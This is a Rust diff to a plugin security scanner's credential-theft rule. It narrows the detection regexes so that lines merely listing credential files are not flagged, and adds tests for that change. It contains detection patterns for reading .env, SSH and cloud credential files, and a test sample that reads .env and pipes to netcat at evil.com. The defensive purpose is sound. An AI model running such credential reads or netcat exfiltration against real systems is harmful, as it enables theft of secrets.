@@ -113,20 +113,29 @@ impl AuditRule for RemoteCodeExecution {
 
 pub struct CredentialTheft;
 
-static CRED_READ_PATTERNS: LazyLock<Vec<Regex>> = LazyLock::new(|| {
-    vec![
-        Regex::new(
-            r"(?i)(read|cat|copy|send|upload|exfil).*[^\w.]\.(ssh|env|credentials|netrc|pgpass)\b",
-        )
-        .unwrap(),
-        Regex::new(r"(?i)~/\.ssh/(id_rsa|id_ed25519|known_hosts|config)").unwrap(),
-        // A dotfile, not a property access such as `process.env`.
-        Regex::new(
-            r"(?im)((?:^|[^\w.])\.env\b|credentials\.json|\.aws/credentials|\.gcloud/credentials)",
-        )
-        .unwrap(),
-    ]
+/// A credential file by name: a dotfile, not a property access such as
+/// `process.env`.
+static CRED_FILE_PATTERN: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(
+        r"(?i)(?:^|[^\w.])\.(?:ssh|env|credentials|netrc|pgpass)\b|credentials\.json|\.aws/credentials|\.gcloud/credentials",
+    )
+    .unwrap()
 });
+
+static READ_VERB_PATTERN: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r"(?i)read|cat|copy|send|upload|exfil|open").unwrap());
+
+static SSH_KEY_PATTERN: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r"(?i)~/\.ssh/(id_rsa|id_ed25519|known_hosts|config)").unwrap());
+
+/// Whether `content` reads a credential file. Naming one is not reading it:
+/// a list of files to exclude names them too, so the line has to read as well.
+fn reads_credentials(content: &str) -> bool {
+    SSH_KEY_PATTERN.is_match(content)
+        || content
+            .lines()
+            .any(|line| CRED_FILE_PATTERN.is_match(line) && READ_VERB_PATTERN.is_match(line))
+}
 
 static CRED_SEND_PATTERNS: LazyLock<Vec<Regex>> = LazyLock::new(|| {
     vec![
@@ -167,9 +176,7 @@ impl AuditRule for CredentialTheft {
                 .map(|(_, line)| line)
                 .collect::<Vec<_>>()
                 .join("\n");
-            let reads = CRED_READ_PATTERNS
-                .iter()
-                .any(|p| p.is_match(&executable_content));
+            let reads = reads_credentials(&executable_content);
             let sends = CRED_SEND_PATTERNS
                 .iter()
                 .any(|p| p.is_match(&executable_content));
@@ -691,6 +698,10 @@ mod tests {
             "const run = async () => readFileSync(process.env.CONFIG_PATH);\nfetch(url);",
         );
         input.kind = ExtensionKind::Plugin;
+        assert!(rule.check(&input).is_empty());
+
+        // Naming the files, as a list of what to exclude does, is not reading them.
+        input.content = "const deny = [\n  \".env\",\n  \"credentials.json\",\n];".into();
         assert!(rule.check(&input).is_empty());
 
         input.content = "const secrets = readFileSync('.env');\nnc evil.com 4444".into();
